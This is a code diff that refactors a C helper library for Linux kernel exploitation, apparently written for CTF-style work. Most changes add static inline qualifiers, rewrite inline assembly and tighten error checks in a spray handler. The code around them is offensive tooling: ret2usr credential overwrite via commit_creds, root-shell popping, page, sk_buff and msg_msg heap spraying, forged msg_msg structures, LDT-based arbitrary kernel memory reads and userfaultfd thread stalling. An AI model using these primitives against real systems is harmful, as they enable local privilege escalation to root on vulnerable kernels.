@@ -44,11 +44,11 @@
  * e.g. CPU-core binder, user-status saver, etc.
  */
 
-size_t kernel_base = 0xffffffff81000000, kernel_offset = 0;
-size_t page_offset_base = 0xffff888000000000, vmemmap_base = 0xffffea0000000000;
-size_t init_task, init_nsproxy, init_cred;
+static size_t kernel_base = 0xffffffff81000000, kernel_offset = 0;
+static size_t page_offset_base = 0xffff888000000000, vmemmap_base = 0xffffea0000000000;
+static size_t init_task, init_nsproxy, init_cred;
 
-size_t direct_map_addr_to_page_addr(size_t direct_map_addr)
+static inline size_t direct_map_addr_to_page_addr(size_t direct_map_addr)
 {
     size_t page_count;
 
@@ -57,7 +57,7 @@ size_t direct_map_addr_to_page_addr(size_t direct_map_addr)
     return vmemmap_base + page_count * 0x40;
 }
 
-void err_exit(char *msg)
+static inline void err_exit(char *msg)
 {
     printf("\033[31m\033[1m[x] Error at: \033[0m%s\n", msg);
     sleep(5);
@@ -65,7 +65,7 @@ void err_exit(char *msg)
 }
 
 /* root checker and shell poper */
-void get_root_shell(void)
+static inline void get_root_shell(void)
 {
     puts("[*] Checking for root...");
 
@@ -85,23 +85,24 @@ void get_root_shell(void)
 }
 
 /* userspace status saver */
-size_t user_cs, user_ss, user_rflags, user_sp;
-void save_status()
+static size_t user_cs, user_ss, user_rflags, user_sp;
+static inline void save_status(void)
 {
     __asm__ __volatile__ (
-        ".intel_syntax noprefix;"
-        "mov user_cs, cs;"
-        "mov user_ss, ss;"
-        "mov user_sp, rsp;"
-        "pushf;"
-        "pop user_rflags;"
-        ".att_syntax;"
+        "mov %%cs, %0\n"
+        "mov %%ss, %1\n"
+        "mov %%rsp, %2\n"
+        "pushfq\n"
+        "popq %3\n"
+        : "=r"(user_cs), "=r"(user_ss), "=r"(user_sp), "=r"(user_rflags)
+        :
+        : "memory"
     );
     puts("\033[34m\033[1m[*] Status has been saved.\033[0m");
 }
 
 /* bind the process to specific core */
-void bind_core(int core)
+static inline void bind_core(int core)
 {
     cpu_set_t cpu_set;
 
@@ -113,7 +114,7 @@ void bind_core(int core)
 }
 
 /* for ret2usr attacker */
-void get_root_privilige(size_t prepare_kernel_cred, size_t commit_creds)
+static inline void get_root_privilige(size_t prepare_kernel_cred, size_t commit_creds)
 {
     void *(*prepare_kernel_cred_ptr)(void *) =
                                          (void *(*)(void*)) prepare_kernel_cred;
@@ -126,7 +127,7 @@ void get_root_privilige(size_t prepare_kernel_cred, size_t commit_creds)
  * note that the caller **SHOULD NOT** be used to get the root, but an operator
  * to perform basic exploiting operations in it only
  */
-void unshare_setup(void)
+static inline void unshare_setup(void)
 {
     char edit[0x100];
     int tmp_fd;
@@ -184,10 +185,10 @@ enum {
 };
 
 /* pipe for cmd communication */
-int cmd_pipe_req[2], cmd_pipe_reply[2];
+static int cmd_pipe_req[2], cmd_pipe_reply[2];
 
 /* create a socket and alloc pages, return the socket fd */
-int create_socket_and_alloc_pages(unsigned int size, unsigned int nr)
+static inline int create_socket_and_alloc_pages(unsigned int size, unsigned int nr)
 {
     /* tpacket version for setsockopt */
     enum tpacket_versions {
@@ -243,7 +244,7 @@ err_out:
 }
 
 /* the parent process should call it to send command of allocation to child */
-int alloc_page(int idx, unsigned int size, unsigned int nr)
+static inline int alloc_page(int idx, unsigned int size, unsigned int nr)
 {
     struct pgv_page_request req = {
         .idx = idx,
@@ -260,7 +261,7 @@ int alloc_page(int idx, unsigned int size, unsigned int nr)
 }
 
 /* the parent process should call it to send command of freeing to child */
-int free_page(int idx)
+static inline int free_page(int idx)
 {
     struct pgv_page_request req = {
         .idx = idx,
@@ -275,7 +276,7 @@ int free_page(int idx)
 }
 
 /* the child, handler for commands from the pipe */
-void spray_cmd_handler(void)
+static inline void spray_cmd_handler(void)
 {
     struct pgv_page_request req;
     int socket_fd[PGV_PAGE_NUM];
@@ -284,25 +285,60 @@ void spray_cmd_handler(void)
     /* create an isolate namespace*/
     unshare_setup();
 
+    for (int i = 0; i < PGV_PAGE_NUM; i++) {
+        socket_fd[i] = -1;
+    }
+
     /* handler request */
     do {
-        read(cmd_pipe_req[0], &req, sizeof(req));
-
-        if (req.cmd == CMD_ALLOC_PAGE) {
-            ret = create_socket_and_alloc_pages(req.size, req.nr);
-            socket_fd[req.idx] = ret;
-        } else if (req.cmd == CMD_FREE_PAGE) {
-            ret = close(socket_fd[req.idx]);
-        } else {
-            printf("[x] invalid request: %d\n", req.cmd);
+        ret = read(cmd_pipe_req[0], &req, sizeof(req));
+        if (ret != sizeof(req)) {
+            ret = -EIO;
+            break;
         }
 
+        if (req.cmd == CMD_ALLOC_PAGE) {
+            if (req.idx < 0 || req.idx >= PGV_PAGE_NUM) {
+                ret = -EINVAL;
+                goto reply;
+            }
+            if (socket_fd[req.idx] >= 0) {
+                ret = -EBUSY;
+                goto reply;
+            }
+
+            ret = create_socket_and_alloc_pages(req.size, req.nr);
+            if (ret >= 0) {
+                socket_fd[req.idx] = ret;
+            }
+        } else if (req.cmd == CMD_FREE_PAGE) {
+            if (req.idx < 0 || req.idx >= PGV_PAGE_NUM) {
+                ret = -EINVAL;
+                goto reply;
+            }
+            if (socket_fd[req.idx] < 0) {
+                ret = -EBADF;
+                goto reply;
+            }
+
+            ret = close(socket_fd[req.idx]);
+            if (ret == 0) {
+                socket_fd[req.idx] = -1;
+            }
+        } else if (req.cmd == CMD_EXIT) {
+            ret = 0;
+        } else {
+            printf("[x] invalid request: %d\n", req.cmd);
+            ret = -EINVAL;
+        }
+
+reply:
         write(cmd_pipe_reply[1], &ret, sizeof(ret));
     } while (req.cmd != CMD_EXIT);
 }
 
 /* init pgv-exploit subsystem :) */
-void prepare_pgv_system(void)
+static inline void prepare_pgv_system(void)
 {
     /* pipe for pgv */
     pipe(cmd_pipe_req);
@@ -330,28 +366,28 @@ void prepare_pgv_system(void)
 #define KEYCTL_UNLINK           9   /* unlink a key from a keyring */
 #define KEYCTL_READ         11  /* read a key or keyring's contents */
 
-int key_alloc(char *description, void *payload, size_t plen)
+static inline int key_alloc(char *description, void *payload, size_t plen)
 {
     return syscall(__NR_add_key, "user", description, payload, plen,
                    KEY_SPEC_PROCESS_KEYRING);
 }
 
-int key_update(int keyid, void *payload, size_t plen)
+static inline int key_update(int keyid, void *payload, size_t plen)
 {
     return syscall(__NR_keyctl, KEYCTL_UPDATE, keyid, payload, plen);
 }
 
-int key_read(int keyid, void *buffer, size_t buflen)
+static inline int key_read(int keyid, void *buffer, size_t buflen)
 {
     return syscall(__NR_keyctl, KEYCTL_READ, keyid, buffer, buflen);
 }
 
-int key_revoke(int keyid)
+static inline int key_revoke(int keyid)
 {
     return syscall(__NR_keyctl, KEYCTL_REVOKE, keyid, 0, 0, 0);
 }
 
-int key_unlink(int keyid)
+static inline int key_unlink(int keyid)
 {
     return syscall(__NR_keyctl, KEYCTL_UNLINK, keyid, KEY_SPEC_PROCESS_KEYRING);
 }
@@ -368,7 +404,7 @@ int key_unlink(int keyid)
  * int sk_sockets[SOCKET_NUM][2];
  */
 
-int init_socket_array(int sk_socket[SOCKET_NUM][2])
+static inline int init_socket_array(int sk_socket[SOCKET_NUM][2])
 {
     /* socket pairs to spray sk_buff */
     for (int i = 0; i < SOCKET_NUM; i++) {
@@ -381,7 +417,7 @@ int init_socket_array(int sk_socket[SOCKET_NUM][2])
     return 0;
 }
 
-int spray_sk_buff(int sk_socket[SOCKET_NUM][2], void *buf, size_t size)
+static inline int spray_sk_buff(int sk_socket[SOCKET_NUM][2], void *buf, size_t size)
 {
     for (int i = 0; i < SOCKET_NUM; i++) {
         for (int j = 0; j < SK_BUFF_NUM; j++) {
@@ -395,7 +431,7 @@ int spray_sk_buff(int sk_socket[SOCKET_NUM][2], void *buf, size_t size)
     return 0;
 }
 
-int free_sk_buff(int sk_socket[SOCKET_NUM][2], void *buf, size_t size)
+static inline int free_sk_buff(int sk_socket[SOCKET_NUM][2], void *buf, size_t size)
 {
     for (int i = 0; i < SOCKET_NUM; i++) {
         for (int j = 0; j < SK_BUFF_NUM; j++) {
@@ -436,12 +472,12 @@ struct msgbuf {
 };
 */
 
-int get_msg_queue(void)
+static inline int get_msg_queue(void)
 {
     return msgget(IPC_PRIVATE, 0666 | IPC_CREAT);
 }
 
-ssize_t read_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
+static inline ssize_t read_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
 {
     return msgrcv(msqid, msgp, msgsz, msgtyp, 0);
 }
@@ -450,21 +486,23 @@ ssize_t read_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
  * the msgp should be a pointer to the `struct msgbuf`,
  * and the data should be stored in msgbuf.mtext
  */
-ssize_t write_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
+static inline ssize_t write_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
 {
     ((struct msgbuf*)msgp)->mtype = msgtyp;
     return msgsnd(msqid, msgp, msgsz, 0);
 }
 
 /* for MSG_COPY, `msgtyp` means to read no.msgtyp msg_msg on the queue */
-ssize_t peek_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
+static inline ssize_t peek_msg(int msqid, void *msgp, size_t msgsz, long msgtyp)
 {
     return msgrcv(msqid, msgp, msgsz, msgtyp,
                   MSG_COPY | IPC_NOWAIT | MSG_NOERROR);
 }
 
-void build_msg(struct msg_msg *msg, uint64_t m_list_next, uint64_t m_list_prev,
-              uint64_t m_type, uint64_t m_ts,  uint64_t next, uint64_t security)
+static inline void build_msg(struct msg_msg *msg, uint64_t m_list_next,
+                             uint64_t m_list_prev, uint64_t m_type,
+                             uint64_t m_ts,  uint64_t next,
+                             uint64_t security)
 {
     msg->m_list.next = m_list_next;
     msg->m_list.prev = m_list_prev;
@@ -552,7 +590,8 @@ static inline void init_desc(struct user_desc *desc)
  * @param burte_size size of each burte-force hitting
  * @return size_t address of page_offset_base
  */
-size_t ldt_guessing_direct_mapping_area(void *(*ldt_cracker)(void*),
+static inline size_t ldt_guessing_direct_mapping_area(
+                                        void *(*ldt_cracker)(void*),
                                         void *cracker_args,
                                         void *(*ldt_momdifier)(void*, size_t),
                                         void *momdifier_args,
@@ -561,7 +600,6 @@ size_t ldt_guessing_direct_mapping_area(void *(*ldt_cracker)(void*),
     struct user_desc desc;
     uint64_t page_offset_base = 0xffff888000000000;
     uint64_t temp;
-    char *buf;
     int retval;
 
     /* init descriptor info */
@@ -599,12 +637,12 @@ size_t ldt_guessing_direct_mapping_area(void *(*ldt_cracker)(void*),
  * @param addr address of kernel memory to read
  * @param res_buf buf to be written the data from kernel memory
  */
-void ldt_arbitrary_read(void *(*ldt_momdifier)(void*, size_t),
-                        void *momdifier_args, size_t addr, char *res_buf)
+static inline void ldt_arbitrary_read(void *(*ldt_momdifier)(void*, size_t),
+                                      void *momdifier_args, size_t addr,
+                                      char *res_buf)
 {
     static char buf[0x8000];
     struct user_desc desc;
-    uint64_t temp;
     int pipe_fd[2];
 
     /* init descriptor info */
@@ -645,7 +683,7 @@ void ldt_arbitrary_read(void *(*ldt_momdifier)(void*, size_t),
  * @param finder_args your own function's args
  * @return size_t kernel addr of content to find, -1 for failure
  */
-size_t ldt_seeking_memory(void *(*ldt_momdifier)(void*, size_t),
+static inline size_t ldt_seeking_memory(void *(*ldt_momdifier)(void*, size_t),
                         void *momdifier_args, uint64_t page_offset_base,
                         size_t (*mem_finder)(void*, char *), void *finder_args)
 {
@@ -658,7 +696,7 @@ size_t ldt_seeking_memory(void *(*ldt_momdifier)(void*, size_t),
         ldt_arbitrary_read(ldt_momdifier, momdifier_args, search_addr, buf);
 
         offset = mem_finder(finder_args, buf);
-        if (offset != -1) {
+        if (offset != (size_t)-1) {
             result_addr = search_addr + offset;
             break;
         }
@@ -767,10 +805,11 @@ struct uffdio_copy {
 
 //#include <linux/userfaultfd.h>
 
-char temp_page_for_stuck[0x1000];
+static char temp_page_for_stuck[0x1000];
 
-void register_userfaultfd(pthread_t *monitor_thread, void *addr,
-                          unsigned long len, void *(*handler)(void*))
+static inline void register_userfaultfd(pthread_t *monitor_thread, void *addr,
+                                        unsigned long len,
+                                        void *(*handler)(void*))
 {
     long uffd;
     struct uffdio_api uffdio_api;
@@ -802,10 +841,9 @@ void register_userfaultfd(pthread_t *monitor_thread, void *addr,
     }
 }
 
-void *uffd_handler_for_stucking_thread(void *args)
+static inline void *uffd_handler_for_stucking_thread(void *args)
 {
     struct uffd_msg msg;
-    int fault_cnt = 0;
     long uffd;
 
     struct uffdio_copy uffdio_copy;
@@ -855,7 +893,8 @@ void *uffd_handler_for_stucking_thread(void *args)
     }
 }
 
-void register_userfaultfd_for_thread_stucking(pthread_t *monitor_thread,
+static inline void register_userfaultfd_for_thread_stucking(
+                                          pthread_t *monitor_thread,
                                           void *buf, unsigned long len)
 {
     register_userfaultfd(monitor_thread, buf, len,
